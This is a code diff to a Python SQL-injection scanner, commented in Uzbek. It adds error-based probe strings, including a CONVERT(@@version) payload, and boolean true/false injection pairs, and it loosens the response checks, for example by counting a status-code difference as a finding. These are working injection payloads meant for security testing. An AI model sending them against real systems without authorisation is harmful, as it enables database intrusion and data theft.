@@ -120,7 +120,11 @@ def _load_payloads():
 
 # --- 1) error-based ---
 def check_error(inject, base_body):
-    builtin = ["1'", "1\"", "1')", "1'%", "1' OR '", "1`"]
+    builtin = ["1'", "1\"", "1')", "1'%", "1' OR '", "1`",
+               # Qo'shimcha payloadlar (turli kontekstlar)
+               "'", "\"", "1'))", "1' --", "1' #", "1'/*",
+               "1 AND 1=CONVERT(int, @@version)--",
+               "1' AND '1'='1", "1\\'", "%%'"]
     payloads = list(dict.fromkeys(builtin + _load_payloads()))   # wordlist bilan kengaytirilgan, takrorsiz
     for payload in payloads:
         body, status, _ = inject(payload)
@@ -137,14 +141,25 @@ def check_boolean(inject, base_body):
         ("1%' OR '1'='1' -- ", "1%' AND '1'='2' -- "),
         ("1' OR 1=1 -- ", "1' AND 1=2 -- "),
         ("1 OR 1=1", "1 AND 1=2"),
+        # Qo'shimcha variantlar (turli DBMS va filtrlarga mos)
+        ("1' OR '1'='1'-- ", "1' AND '1'='2'-- "),
+        ("1') OR ('1'='1' -- ", "1') AND ('1'='2' -- "),
+        ("1\" OR \"1\"=\"1\" -- ", "1\" AND \"1\"=\"2\" -- "),
+        ("1 OR 1=1-- ", "1 AND 1=2-- "),
     ]
     for ptrue, pfalse in pairs:
         tb, ts, _ = inject(ptrue)
         fb, fs, _ = inject(pfalse)
-        if ts != 200 or fs != 200 or not tb or not fb:
+        # Status 200 talab qilmaslik — ba'zi ilovalar 302 yoki boshqa status qaytaradi
+        if not tb or not fb:
             continue
-        if _sim(tb, fb) < 0.9 and _sim(fb, base_body) > _sim(tb, base_body):
-            return True, f"rost('{ptrue.strip()}') ≠ yolg'on('{pfalse.strip()}'), o'xshashlik={_sim(tb, fb):.2f}"
+        # Ikki javob farqli bo'lsa va yolg'on javob bazaviyga o'xshash bo'lsa — boolean SQLi
+        sim_tf = _sim(tb, fb)
+        if sim_tf < 0.9 and _sim(fb, base_body) > sim_tf:
+            return True, f"rost('{ptrue.strip()}') ≠ yolg'on('{pfalse.strip()}'), o'xshashlik={sim_tf:.2f}"
+        # Status code farqi ham boolean SQLi belgisi bo'lishi mumkin
+        if ts != fs and tb and fb:
+            return True, f"rost('{ptrue.strip()}') status={ts} ≠ yolg'on('{pfalse.strip()}') status={fs}"
     return False, ""
 
 
